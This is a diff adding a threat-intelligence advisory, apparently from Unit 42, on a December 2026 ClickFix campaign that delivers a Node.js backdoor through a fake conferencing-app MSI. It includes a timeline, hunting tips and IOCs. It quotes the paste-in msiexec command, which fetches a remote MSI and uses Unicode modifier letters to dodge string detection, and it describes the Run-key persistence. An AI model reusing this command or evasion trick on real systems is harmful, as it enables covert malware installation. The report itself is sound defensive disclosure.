@@ -1,0 +1,79 @@
+2026-12-10 (Thursday): ClickFix Wave Abuses Unicode Msiexec and malicious MSI to Deploy Node.js Backdoor
+
+AUTHORS:
+
+- Tomer Sharabi, Yarden Sasportas
+
+NOTES:
+
+- In December 2026, Unit 42 observed a ClickFix intrusion deploying an evolved Azure30 Node.js backdoor.
+- The Node.js chain was confirmed at one organization; a second saw the same Unicode msiexec command syntax.
+- Compromised websites likely injecting scripts from keywordstatic[.]com prompt a Windows Run paste.
+- The command uses Unicode modifier letters in /package (U+1D9C, U+1D43) with -Q to evade string rules.
+- The MSI impersonates an installer for a popular video conferencing program (64-bit) and stages a bundled Node.js runtime under %LOCALAPPDATA%.
+- Unlike initial Oct 2026 Azure30 builds, Dec 2026 build is evolved.
+- Initial Oct 2026 builds were first reported by ThreatHunter.ai and Blackpoint Cyber.
+- Evolved Dec 2026 build unpacks .pak bundles via tar.exe into node_modules and src.
+- Persistence uses reg.exe add on HKCU\...\Run launching HostRuntime89.vbs about two minutes after launch.
+- Sandbox analysis of the MSI confirms cleartext HTTP on TCP/443 requesting /api/agent/script.
+
+DETAILS:
+
+- Observed Intrusion Timeline (2026-12-07 UTC):
+  -- 18:58:17 UTC: Browser connected over port 443 to ClickFix script host keywordstatic[.]com.
+  -- 18:58:48 UTC: User ran msiexec.exe -Q /pa<U+1D9C>K<U+1D43>Ge "hxxp[:]//fitrecorscs[.]help/ms-calidion" via Win+R.
+  -- 18:58:49 UTC: Windows Installer resolved fitrecorscs[.]help (96.62.217[.]75) and fetched the remote MSI.
+  -- 18:58:56-18:59:00 UTC: MSI wrote node.exe, TanSlate.js, HostRuntime89.vbs, and .pak files to AppData.
+  -- 18:59:01-18:59:07 UTC: msiexec.exe ran wscript.exe //B //Nologo HostRuntime89.vbs, launching TanSlate.js.
+  -- 18:59:10-18:59:12 UTC: TanSlate.js staged %TEMP%\wra-unpack-*.tar and ran tar.exe three times.
+  -- 18:59:13-18:59:27 UTC: OliveTopazDusk.js ran with --setup --start and spawned persistent node.exe.
+  -- 18:59:37 UTC: node.exe connected over TCP/443 to C2 domain fltrecorscs[.]help (96.62.217[.]74).
+  -- 19:01:01 UTC: node.exe rewrote HostRuntime89.vbs and ran reg.exe add/query on HKCU\...\Run\IndigoSepia.
+  -- 19:53:09 UTC onward: Disrupted node.exe retried 96.62.217[.]74:443 six times at 1m, then 15m from 20:13 UTC.
+
+- Sandbox Analysis and Related Delivery Activity (2026-12-04 to 2026-12-09):
+  -- Matched ms-calidion.msi (sharing six dropped hashes) reproduced IndigoSepia and HTTP/443 C2 in sandbox.
+  -- Sandbox traffic included public IP address lookup and GET hxxp[:]//fltrecorscs[.]help:443/api/agent/script.
+  -- A second org saw the same syntax requesting hxxp[:]//farecosdc[.]help/ms-conditions (payload unrecovered).
+  -- Dedicated host 96.62.217[.]75 (default cert CN=fitrecorscs[.]help) also hosts oconlrol[.]help.
+
+- Defenders can look for:
+  -- explorer.exe spawning msiexec.exe with non-ASCII /package or -package flags, -Q/-q, and HTTP(S) URLs.
+  -- Explorer RunMRU entries referencing SysWOW64\msiexec.exe with quiet flags and .help URLs.
+  -- %LOCALAPPDATA%\<ColorName>\runtime\node.exe spawning tar.exe on wra-unpack-*.tar.
+  -- reg.exe adding HKCU\...\Run values invoking wscript.exe //B //Nologo on %LOCALAPPDATA% .vbs scripts.
+  -- Non-TLS HTTP GET requests over TCP/443 to /api/agent/script or /?v=...&nonce=... from node.exe.
+
+INDICATORS:
+
+SHA-256 hashes of matched MSI and MSI-dropped scripts (2026-12-07):
+
+- 02b2d470e1bd063d57603501d393c77ea8c5a4d3d68c974a13181d84798e3d1c (MSI file, ms-calidion.msi)
+- 077fa18cc808a5e96b2e0e4e0632b99048c8881ca2bc2e4c8ab7f47952154001 (Node.js unpacker, TanSlate.js)
+- 4579c1a6d7edca7701bfa562d3b6184d76bf0a3ed1a9e981cd4320f83c24480c (VBScript launcher, MSI drop, HostRuntime89.vbs)
+
+Malicious delivery, injection, and C2 domains and URLs:
+
+- fitrecorscs[.]help (MSI delivery domain)
+- hxxp[:]//fitrecorscs[.]help/ms-calidion (MSI delivery URL)
+- fltrecorscs[.]help (Node.js backdoor C2 domain)
+- hxxp[:]//fltrecorscs[.]help:443/api/agent/script (Sandbox-observed cleartext HTTP/443 C2 endpoint)
+- oconlrol[.]help (Related MSI delivery domain on shared IP 96.62.217[.]75)
+- farecosdc[.]help (Related ClickFix delivery domain; payload unrecovered)
+- hxxp[:]//farecosdc[.]help/ms-conditions (Related ClickFix URL; payload unrecovered)
+- keywordstatic[.]com (ClickFix web-injection script host)
+- hxxps[:]//keywordstatic[.]com/semantic.js (Externally corroborated ClickFix script URL)
+
+Malicious delivery and C2 IP addresses:
+
+- 96.62.217[.]74 (C2 server hosting fltrecorscs[.]help on TCP/443)
+- 96.62.217[.]75 (Dedicated delivery server hosting fitrecorscs[.]help and oconlrol[.]help)
+
+File names, paths, and Registry keys:
+
+- %LOCALAPPDATA%\IndigoSepia\runtime\node.exe
+- %LOCALAPPDATA%\IndigoSepia\HostRuntime89.vbs
+- %LOCALAPPDATA%\IndigoSepia\TanSlate.js
+- %LOCALAPPDATA%\IndigoSepia\app\src\OliveTopazDusk.js
+- %LOCALAPPDATA%\IndigoSepia\_anchor_unpack\
+- %LOCALAPPDATA%\IndigoSepia\app\deps.pak
